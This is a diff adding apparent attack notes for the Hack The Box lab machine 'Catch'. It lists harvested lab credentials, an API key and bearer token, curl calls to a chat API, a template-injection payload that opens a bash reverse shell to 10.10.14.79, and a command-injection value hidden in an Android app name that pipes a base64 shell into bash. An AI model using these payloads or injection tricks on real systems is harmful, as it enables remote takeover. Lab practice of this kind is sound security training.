@@ -1,0 +1,24 @@
+host: status.catch.htb:8000
+--> login
+user: john
+pass: E}V!mywu_69T4C}W
+api_key: 7GVCqTY5abrox48Nct8j 
+
+curl -H "Authorization: bearer NjFiODZhZWFkOTg0ZTI0NTEwMzZlYjE2OmQ1ODg0NjhmZjhiYWU0NDYzNzlhNTdmYTJiNGU2M2EyMzY4MjI0MzM2YjU5NDljNQ==" -i   http://10.10.11.150:5000/rooms
+curl -H "Authorization: bearer NjFiODZhZWFkOTg0ZTI0NTEwMzZlYjE2OmQ1ODg0NjhmZjhiYWU0NDYzNzlhNTdmYTJiNGU2M2EyMzY4MjI0MzM2YjU5NDljNQ==" -i   http://10.10.11.150:5000/rooms/61b86b28d984e2451036eb17/messages
+
+--> http://status.catch.htb:8000/dashboard/templates/create
+Template:
+{{["bash -c 'sh -i >&/dev/tcp/10.10.14.79/4554 0>&1'"]|filter("system")|join(",")}}
+
+user: will
+pass: s2#4Fg0_%3!
+
+
+--> /opt/mdm/verify.sh
+
+APP_NAME
+<?xml version="1.0" encoding="utf-8"?>
+<resources>
+    <string name="app_name">Catch; echo  you base64 shell code | base64 -d | bash -i </string>
+</resources> 
